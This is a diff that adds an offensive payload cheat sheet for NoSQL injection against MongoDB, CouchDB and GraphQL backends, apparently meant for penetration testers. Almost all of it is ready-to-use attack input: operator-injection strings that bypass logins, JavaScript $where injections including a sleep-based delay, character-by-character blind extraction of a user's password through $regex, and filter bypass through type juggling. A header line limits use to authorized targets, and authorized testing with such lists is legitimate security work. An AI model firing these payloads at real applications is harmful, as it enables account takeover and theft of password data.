@@ -1,0 +1,62 @@
+# NoSQL Injection (MongoDB, CouchDB, and operator-based backends)
+# Auth bypass, blind extraction, operator injection, JS evaluation.
+# Authorized targets only. Tool: nosqlmap, or manual with Burp.
+
+# ── 1. Auth bypass — JSON body ────────────────────────────────────────────────
+{"username":{"$ne":null},"password":{"$ne":null}}
+{"username":{"$ne":"x"},"password":{"$ne":"x"}}
+{"username":{"$gt":""},"password":{"$gt":""}}
+{"username":"admin","password":{"$ne":"x"}}
+{"username":{"$in":["admin","administrator","root"]},"password":{"$ne":"x"}}
+{"username":{"$regex":"^admin"},"password":{"$ne":"x"}}
+
+# ── 2. Auth bypass — URL / form (bracket operator injection) ──────────────────
+username[$ne]=x&password[$ne]=x
+username[$gt]=&password[$gt]=
+username[$regex]=admin&password[$ne]=x
+user[$ne]=null&pass[$ne]=null
+# URL-encoded:
+username%5B%24ne%5D=x&password%5B%24ne%5D=x
+
+# ── 3. Operator injection in a value ──────────────────────────────────────────
+admin'||'1'=='1
+admin'||'1'=='1'%00
+'; return true; var x='
+' && this.password.match(/.*/)//+%00
+# where clause / $where JS evaluation (if $where is reachable):
+{"$where":"this.password.length > 0"}
+{"$where":"sleep(5000)"}                       # time-based blind (DoS-ish, be careful)
+{"$where":"return true"}
+
+# ── 4. Blind data extraction via $regex (char-by-char) ────────────────────────
+# Confirm the first char of the password of a known user:
+{"username":"admin","password":{"$regex":"^a"}}
+{"username":"admin","password":{"$regex":"^b"}}
+# ...iterate ^aa, ^ab ... until the response flips to "login success".
+# URL form:
+username=admin&password[$regex]=^a.*
+# Length oracle:
+{"username":"admin","password":{"$regex":"^.{8}$"}}
+
+# ── 5. $where / mapReduce / aggregation JS (RCE-ish on old Mongo) ─────────────
+{"$where":"function(){return true}"}
+# Server-Side JS was removed by default in modern Mongo; test legacy stacks.
+
+# ── 6. Type juggling / array injection ────────────────────────────────────────
+# Send a param as an array where a string is expected:
+role[]=admin
+id[]=1&id[]=2
+# Some ODMs cast arrays oddly → filter bypass.
+
+# ── 7. CouchDB / other ────────────────────────────────────────────────────────
+# _all_docs, _users, _config exposure; Mango selectors:
+{"selector":{"_id":{"$gt":null}}}
+{"selector":{"password":{"$regex":"(?i)."}}}
+
+# ── 8. GraphQL + NoSQL operator pass-through (Hasura/Prisma) ───────────────────
+{"query":"{ users(where:{role:{_eq:\"admin\"}}){ email } }"}
+{"query":"{ users(where:{password:{_gt:\"\"}}){ email } }"}
+
+# ── CONFIRM ───────────────────────────────────────────────────────────────────
+# Auth bypass = logged in as another user. Blind = reproducible true/false oracle
+# (n>=10 trials for timing). Report the extracted data or the bypassed login.
